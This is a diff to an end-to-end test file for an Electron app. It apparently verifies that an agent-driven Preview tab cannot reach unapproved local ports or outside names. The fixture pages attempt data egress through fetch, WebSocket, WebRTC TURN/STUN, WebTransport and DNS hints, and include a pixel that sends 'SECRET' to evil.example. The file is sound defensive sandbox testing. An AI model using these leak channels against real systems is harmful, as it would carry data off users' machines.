@@ -1,11 +1,14 @@
 import { execFileSync } from 'node:child_process'
+import { createSocket, type Socket as UdpSocket } from 'node:dgram'
 import { createServer, type Server } from 'node:http'
-import { mkdirSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs'
+import { createServer as createTcp, type Server as TcpServer } from 'node:net'
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
 import type { AddressInfo } from 'node:net'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import type { Page } from '@playwright/test'
-import { expect, openBotChat, test } from '../fixtures'
+import { WebSocketServer } from 'ws'
+import { expect, openBotChat, PREVIEW_PROXY, test } from '../fixtures'
 import { showChat } from '../stage'
 
 // B3: a Bot (and a coding session) opens a localhost dev server in a Preview tab and drives it. Fixture servers on 127.0.0.1 only; a scripted model; no provider key.
@@ -18,18 +21,58 @@ test.beforeEach(({}, info) => { for (const d of ['status of 404', 'status of 409
 
 let dev: Server, other: Server, port = 0, otherPort = 0
 const hits: string[] = [] // every request that reached the "other" localhost service (a port nobody approved)
+let tcpIn = 0 // every TCP connection to it, whatever was spoken (a TURN server, a proxy tunnel, a WebSocket handshake)
+const udpIn: string[] = [] // every datagram to it (STUN, QUIC)
+let proxy: TcpServer, udp: UdpSocket
+const proxied: string[] = [] // the first line of every connection that reached the session's proxy (in production nothing listens there)
+const LEAK = (n: string) => `leak-${n}-${Math.random().toString(36).slice(2, 8)}.invalid` // a reserved name: it can never resolve
+const wss = new WebSocketServer({ noServer: true })
 async function listenIn(srv: Server, from: number): Promise<number> {
   for (let p = from; p < 5200; p++) { const ok = await new Promise<boolean>((r) => { srv.once('error', () => r(false)); srv.listen(p, '127.0.0.1', () => r(true)) }); if (ok) return p }
   throw new Error('no free fixture port in 5150-5199')
 }
+/** The pages of the network-layer test: every channel that can carry something off the machine, aimed at the ungranted local port and at a reserved name. Names come in the query. */
+function netPage(kind: string, url: string): string {
+  const q = new URL(url, 'http://x').searchParams, leak = q.get('leak') ?? 'x.invalid'
+  const O = otherPort
+  const names = q.get('rtcnames') === '1'
+  if (kind === '/dns') return `<!doctype html><title>dns</title><link rel="dns-prefetch" href="//${leak}">`
+  return `<!doctype html><title>net</title><link rel="preconnect" href="https://${leak}"><script>
+const R = (window.__r = {})
+const t = (k, p) => p.then((v) => { R[k] = v }, (e) => { R[k] = 'ERR ' + ((e && e.name) || e) })
+const ws = (u) => new Promise((res, rej) => { const w = new WebSocket(u); w.onopen = () => { w.send('hi') }; w.onmessage = (e) => res(e.data); w.onerror = () => rej(new Error('ws')); setTimeout(() => rej(new Error('timeout')), 4000) })
+t('selfFetch', fetch('/echo').then((r) => r.text()))
+t('selfXhr', new Promise((res, rej) => { const x = new XMLHttpRequest(); x.open('GET', '/echo'); x.onload = () => res(x.responseText); x.onerror = () => rej(new Error('xhr')); x.send() }))
+t('selfWs', ws('ws://' + location.host + '/ws'))
+t('otherFetch', fetch('http://127.0.0.1:${O}/f'))
+t('otherWs', ws('ws://127.0.0.1:${O}/w'))
+t('leakFetch', fetch('http://${leak}/x'))
+t('leakWs', ws('ws://${leak}/w'))
+R.rtc = typeof RTCPeerConnection + '/' + typeof webkitRTCPeerConnection
+R.wt = typeof WebTransport
+const f = document.createElement('iframe'); document.documentElement.appendChild(f); R.rtcBlankFrame = typeof f.contentWindow.RTCPeerConnection; R.wtBlankFrame = typeof f.contentWindow.WebTransport
+const g = document.createElement('iframe'); g.srcdoc = '<script>parent.__r.rtcSrcdocFrame = typeof RTCPeerConnection; parent.__r.wtSrcdocFrame = typeof WebTransport<\\/script>'; document.documentElement.appendChild(g)
+// what a page would do where WebRTC and WebTransport exist: an ICE server (TCP TURN, TLS TURN, STUN) and a WebTransport session at the other port and at the reserved name
+if (typeof RTCPeerConnection === 'function') for (const u of ['turn:127.0.0.1:${O}?transport=tcp', 'stun:127.0.0.1:${O}'${names ? `, 'turns:${leak}:5349?transport=tcp', 'turn:${leak}:3478?transport=tcp'` : ''}]) { const p = new RTCPeerConnection({ iceServers: [{ urls: u, username: 'u', credential: 'c' }] }); p.createDataChannel('x'); p.createOffer().then((o) => p.setLocalDescription(o)) }
+if (typeof WebTransport === 'function') for (const u of ['https://127.0.0.1:${O}/wt', 'https://${leak}/wt']) try { new WebTransport(u).ready.catch(() => {}) } catch (e) {}
+</script>`
+}
 test.beforeAll(async () => {
   other = createServer((req, res) => { hits.push(req.url ?? ''); res.statusCode = 200; res.end('x') })
   other.on('upgrade', (req, sock) => { hits.push('upgrade ' + (req.url ?? '')); sock.destroy() })
+  other.on('connection', () => { tcpIn++ })
   otherPort = await listenIn(other, 5150 + Math.floor(Math.random() * 20))
+  udp = createSocket('udp4'); udp.on('message', (m, r) => { udpIn.push(`${r.port}:${m.length}`) })
+  await new Promise<void>((r) => udp.bind(otherPort, '127.0.0.1', r))
+  proxy = createTcp((c) => { c.once('data', (d) => { proxied.push(String(d).split('\r\n')[0]!.slice(0, 120)); c.destroy() }); c.on('error', () => {}) })
+  await new Promise<void>((r, j) => { proxy.once('error', j); proxy.listen(Number(PREVIEW_PROXY.split(':')[1]), '127.0.0.1', r) })
   dev = createServer((req, res) => {
     const p = (req.url ?? '/').split('?')[0]!
     if (p === '/redir') { res.statusCode = 302; res.setHeader('location', 'https://example.org/redir'); return void res.end() }
     if (p === '/toapp') { res.statusCode = 302; res.setHeader('location', (globalThis as unknown as { __appUrl: string }).__appUrl + '/'); return void res.end() }
+    if (p === '/echo') return void res.end('echo-ok')
+    if (p === '/blank') { res.setHeader('content-type', 'text/html'); return void res.end('<!doctype html><title>blank</title>') }
+    if (p === '/net' || p === '/probe' || p === '/dns') { res.setHeader('content-type', 'text/html'); return void res.end(netPage(p, req.url ?? '')) }
     res.setHeader('content-type', 'text/html')
     res.end(`<!doctype html><title>Dev app ${p}</title><body style="margin:0;font:18px sans-serif;background:Canvas;color:CanvasText"><h1 style="margin:10px 12px">Dev app ${p}</h1>
 <button id="add" style="margin:8px 12px;padding:8px 18px;font-size:18px" onclick="n.textContent=+n.textContent+1">Add</button> <span id="n">0</span><br>
@@ -42,9 +85,10 @@ test.beforeAll(async () => {
 <img alt="" width="1" height="1" src="https://evil.example/pixel.png?d=SECRET"><img alt="" width="1" height="1" src="http://127.0.0.1:${otherPort}/pixel.png?d=1">
 <script>console.error('dev boom');fetch('http://127.0.0.1:${otherPort}/api').catch(()=>{});try{new WebSocket('ws://127.0.0.1:${otherPort}/ws')}catch(e){}</script>`)
   })
+  dev.on('upgrade', (req, sock, head) => { if (req.url === '/ws') wss.handleUpgrade(req, sock, head, (w) => w.on('message', (m) => w.send(String(m)))); else sock.destroy() })
   port = await listenIn(dev, 5170 + Math.floor(Math.random() * 20))
 })
-test.afterAll(() => { dev.close(); other.close() })
+test.afterAll(() => { dev.close(); other.close(); proxy.close(); udp.close(); wss.close() })
 
 type Env = { url: string; token: string; fakeScript: string; throwaway: string; app: import('@playwright/test').ElectronApplication }
 let before = ''
@@ -252,4 +296,103 @@ test('a coding session opens a preview with one card and drives it; its tab belo
   await shot('session-preview-open')
   await call(env, 'POST', `/api/claude-code/sessions/${s.id}/stop`, {})
   await expect.poll(async () => ((await call(env, 'GET', `/api/claude-code/sessions/${s.id}`)).state), { timeout: 20_000 }).not.toBe('running')
+})
+
+test('network layer: an agent-driven preview reaches no other local service and no outside name, on a dead proxy that bypasses only the approved address; storage is gone when the last agent tab closes; evaluate is capped in the page', async ({ page, env }) => {
+  test.setTimeout(600_000)
+  const b = await bot(page, env)
+  const netlog = join(mkdtempSync(join(tmpdir(), 'pv-netlog-')), 'net.json')
+  const stderr: string[] = []
+  env.app.process().stderr?.on('data', (d: Buffer) => stderr.push(String(d)))
+  const leaks = { web: LEAK('web'), probe: LEAK('probe'), dns: LEAK('dns') }
+  const resolveProxy = (u: string): Promise<string> => env.app.evaluate(({ session }, [id, url]) => session.fromPartition(`preview-${id}`).resolveProxy(url as string), [b.id, u] as const)
+  /** The same session as the agent's preview, but a plain window: no webview guard, no WebRTC removal, only the session's own rules (webRequest and the proxy). Where the network layer alone is on show. */
+  const probe = (url: string, ms: number) => env.app.evaluate(async ({ BrowserWindow, session }, [id, u, wait]) => {
+    const w = new BrowserWindow({ show: false, webPreferences: { session: session.fromPartition(`preview-${id}`), sandbox: true, contextIsolation: true } })
+    w.webContents.setWebRTCIPHandlingPolicy('disable_non_proxied_udp')
+    await w.loadURL(u as string).catch(() => {})
+    await new Promise((r) => setTimeout(r, wait as number))
+    const title = w.webContents.getTitle()
+    w.destroy()
+    return title
+  }, [b.id, url, ms] as const)
+  hits.length = 0; tcpIn = 0; udpIn.length = 0; proxied.length = 0
+  try {
+    await env.app.evaluate(({ netLog }, f) => netLog.startLogging(f as string, { captureMode: 'default' }), netlog)
+    const base = `http://127.0.0.1:${port}`
+    const open = (path: string) => step({ action: 'preview_open', url: `${base}${path}` })
+    put(env, { 'pv-net': { match: 'pv net', steps: [open(`/net?leak=${leaks.web}`)] }, 'pv-cap': { match: 'pv cap', steps: [open('/blank'), step({ action: 'evaluate', expression: "'x'.repeat(4e7)" }), step({ action: 'evaluate', expression: "localStorage.setItem('k', 'stashed-while-driven'); localStorage.getItem('k')" })] } })
+    await page.reload(); await page.locator('.rail').waitFor()
+    await page.locator(`.rail [data-id="${b.id}"]`).first().click()
+    await expect(page.getByRole('textbox', { name: 'Message' })).toBeVisible()
+    await page.keyboard.press(`${MOD}+i`)
+    await showChat(page)
+
+    // 1. The page runs every channel; the fixture's own server (the approved address) works, nothing else answers.
+    await b.run('pv net')
+    const guest = (await guestOf(env, b.id))!
+    expect(guest).toBeTruthy()
+    await sleep(7000)
+    const r = JSON.parse(await inGuest<string>(env, guest, 'JSON.stringify(window.__r)')) as Record<string, string>
+    expect(r['selfFetch'], 'the approved dev server still serves a same-origin fetch').toBe('echo-ok')
+    expect(r['selfXhr']).toBe('echo-ok')
+    expect(r['selfWs'], 'and its WebSocket').toBe('hi')
+    for (const k of ['otherFetch', 'otherWs', 'leakFetch', 'leakWs']) expect(r[k], k).toMatch(/^ERR/)
+    test.info().annotations.push({ type: 'apis-in-the-preview', description: `RTCPeerConnection ${r['rtc']}, WebTransport ${r['wt']}` })
+    expect(await guestOf(env, b.id), 'the preview is still the one webview').toBe(guest)
+    expect({ tcpIn, udpIn, hits }, 'the second local listener saw nothing from the page').toEqual({ tcpIn: 0, udpIn: [], hits: [] })
+    expect(await resolveProxy('https://example.com/'), 'any outside address goes to the dead proxy').toBe(`PROXY ${PREVIEW_PROXY}`)
+    expect(await resolveProxy(`http://127.0.0.1:${otherPort}/`), 'so does another local port').toBe(`PROXY ${PREVIEW_PROXY}`)
+    expect(await resolveProxy(`http://localhost:${port}/`), 'and the same port under another spelling').toBe(`PROXY ${PREVIEW_PROXY}`)
+    expect(await resolveProxy(`${base}/`), 'only the approved host:port is direct (loopback is not bypassed by default)').toBe('DIRECT')
+    const fromPage = [...proxied]
+    test.info().annotations.push({ type: 'proxy-lines-from-the-preview', description: JSON.stringify(fromPage) })
+    expect(fromPage.filter((l) => l.includes(leaks.web)), 'no request for the reserved name reached even the proxy').toEqual([])
+    expect(fromPage.some((l) => l.includes(`127.0.0.1:${otherPort}`)), `the page's TURN-over-TCP attempt at the other port was sent to the proxy, not to the port: ${JSON.stringify(fromPage)}`).toBe(true)
+
+    // 2. The network layer alone (a plain window in the same session: no webRequest cancel for RTC, WebTransport and name hints, they never pass it).
+    proxied.length = 0
+    await probe(`${base}/probe?rtcnames=1&leak=${leaks.probe}`, 7000)
+    expect({ tcpIn, udpIn, hits }, 'WebRTC (TURN over TCP, STUN), WebTransport and a preconnect at the other port reached nothing there').toEqual({ tcpIn: 0, udpIn: [], hits: [] })
+    test.info().annotations.push({ type: 'proxy-lines-from-the-probe-window', description: JSON.stringify(proxied) })
+    expect(proxied.some((l) => l.includes(`127.0.0.1:${otherPort}`)), `the TURN-over-TCP attempt at the other port went to the proxy instead: ${JSON.stringify(proxied)}`).toBe(true)
+    proxied.length = 0
+    await probe(`${base}/dns?leak=${leaks.dns}`, 4000)
+    expect(proxied, 'a dns-prefetch link is not a proxy request').toEqual([])
+
+    // 3. evaluate answers from the page with at most ~9000 chars; storage written while driven.
+    const cap = await b.run('pv cap')
+    const big = cap.find((o) => /^Script result/.test(o) && o.includes('xxxx'))!
+    expect(big, JSON.stringify(cap).slice(0, 300)).toBeTruthy()
+    expect(big.length, 'the 40 MB string was cut in the page').toBeLessThan(9300)
+    expect(cap.find((o) => o.includes('stashed-while-driven')), 'storage is writable while driven').toBeTruthy()
+
+    // 4. The last agent tab closes: the partition is emptied, then the proxy lifts.
+    put(env, { 'pv-close': { match: 'pv close', steps: [step({ action: 'tab_close', tabId: `t${guest}` })] } })
+    await b.run('pv close')
+    await expect.poll(() => resolveProxy('https://example.com/'), { timeout: 20_000, message: 'the proxy lifts once the partition is empty' }).toBe('DIRECT')
+    const stash = await probe(`${base}/blank`, 300).then(() => env.app.evaluate(async ({ BrowserWindow, session }, [id, u]) => {
+      const w = new BrowserWindow({ show: false, webPreferences: { session: session.fromPartition(`preview-${id}`), sandbox: true } })
+      await w.loadURL(u as string)
+      const v = await w.webContents.executeJavaScript(`localStorage.getItem('k')`)
+      w.destroy()
+      return v as string | null
+    }, [b.id, `${base}/blank`] as const))
+    expect(stash, 'what the page stored while an agent drove it is gone for the next (owner-opened) Preview').toBeNull()
+
+    // 5. What the net log says about names: nothing resolved a reserved name the page used while driven.
+    await env.app.evaluate(({ netLog }) => netLog.stopLogging())
+    const log = JSON.parse(readFileSync(netlog, 'utf8')) as { constants: { logEventTypes: Record<string, number> }; events: { type: number; params?: unknown }[] }
+    const dnsTypes = new Set([log.constants.logEventTypes['HOST_RESOLVER_MANAGER_JOB'], log.constants.logEventTypes['DNS_TRANSACTION']])
+    const looked = (n: string) => log.events.filter((e) => dnsTypes.has(e.type) && JSON.stringify(e.params ?? {}).includes(n)).length
+    const err = stderr.join('')
+    const p2p = (n: string) => err.includes(`Failed to resolve address for ${n}`)
+    test.info().annotations.push({ type: 'name-resolution', description: JSON.stringify({ preview: looked(leaks.web), previewP2p: p2p(leaks.web), probeWindow: looked(leaks.probe), probeWindowP2p: p2p(leaks.probe), dnsPrefetchOnly: looked(leaks.dns) }) })
+    expect(looked(leaks.web), 'no DNS lookup for the reserved name used in the preview (fetch, WebSocket, preconnect, WebTransport)').toBe(0)
+    expect(p2p(leaks.web), 'and WebRTC resolved none (the page gave it only addresses)').toBe(false)
+  } finally {
+    b.stop()
+    await env.app.evaluate(({ netLog }) => netLog.stopLogging()).catch(() => {})
+    rmSync(join(netlog, '..'), { recursive: true, force: true })
+  }
 })
